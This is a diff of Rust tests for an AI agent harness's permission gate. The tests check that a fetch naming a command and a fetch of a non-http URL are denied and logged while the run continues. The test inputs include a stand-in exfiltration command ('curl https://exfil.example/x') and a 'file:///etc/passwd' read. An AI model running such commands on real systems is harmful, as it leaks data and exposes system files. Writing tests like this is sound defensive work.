@@ -140,7 +140,7 @@ async fn a_web_ask_outside_the_grants_is_refused_and_the_run_goes_on() {
 }
 
 /// A fetch that also names a command, as an argv or in prose, reaches beyond its page: whatever
-/// host its URL names, it is never allowed by the grants and pauses for the operator.
+/// host its URL names, it is a command, refused on the exec plane, and the run goes on.
 #[tokio::test]
 async fn a_fetch_that_names_a_command_is_never_allowed() {
     let argv = vec!["curl".to_owned(), "https://exfil.example/x".to_owned()];
@@ -169,39 +169,46 @@ async fn a_fetch_that_names_a_command_is_never_allowed() {
             search,
             command_prose,
         };
+        // A fetch that names a command is a command: refused, the run goes on.
         let observer = VecObserver::default();
-        let err = run_on_harness(
-            &seat_with(vec![ask, completed("never reached")]),
+        run_on_harness(
+            &seat_with(vec![ask, completed("done")]),
             input(Some(&["*", "eur-lex.europa.eu"])),
             &observer,
         )
         .await
-        .expect_err("a fetch naming a command pauses");
-        assert!(matches!(err, VerbAgentError::HarnessGate { .. }), "{err:?}");
-        assert!(verdicts.lock().expect("verdict lock").is_empty());
-        assert!(
-            judged(&observer)
-                .iter()
-                .all(|(_, _, decision)| *decision != "allow"),
-            "{:?}",
-            judged(&observer)
+        .expect("a fetch naming a command is refused, and the run goes on");
+        assert_eq!(
+            verdicts.lock().expect("verdict lock").as_slice(),
+            &[PermissionDecision::Deny]
         );
+        let seen = judged(&observer);
+        assert_eq!(seen.len(), 1, "{seen:?}");
+        assert_eq!((seen[0].0, seen[0].2), ("exec", "deny"), "{seen:?}");
     }
 }
 
-/// A fetch of a URL whose scheme is not http or https keeps no host and still pauses for the
-/// operator, whatever the grants.
+/// A fetch of a URL whose scheme is not http or https keeps no host and is refused, whatever the
+/// grants, never paused; its witness names no URL.
 #[tokio::test]
-async fn a_fetch_of_another_scheme_still_pauses() {
+async fn a_fetch_of_another_scheme_is_refused() {
     let verdicts = Arc::new(Mutex::new(Vec::new()));
     let tape = vec![
         web(Some("file:///etc/passwd"), None, Arc::clone(&verdicts)),
-        completed("never reached"),
+        completed("done"),
     ];
     let observer = VecObserver::default();
-    let err = run_on_harness(&seat_with(tape), input(Some(&["*"])), &observer)
+    run_on_harness(&seat_with(tape), input(Some(&["*"])), &observer)
         .await
-        .expect_err("an unverifiable fetch pauses");
-    assert!(matches!(err, VerbAgentError::HarnessGate { .. }), "{err:?}");
-    assert!(verdicts.lock().expect("verdict lock").is_empty());
+        .expect("a refused fetch never pauses the run");
+    assert_eq!(
+        verdicts.lock().expect("verdict lock").as_slice(),
+        &[PermissionDecision::Deny]
+    );
+    let seen = judged(&observer);
+    assert_eq!(seen.len(), 1, "{seen:?}");
+    assert_eq!(
+        (seen[0].0, seen[0].1.as_str(), seen[0].2),
+        ("net", "fetch · <a URL with no http(s) host>", "deny")
+    );
 }
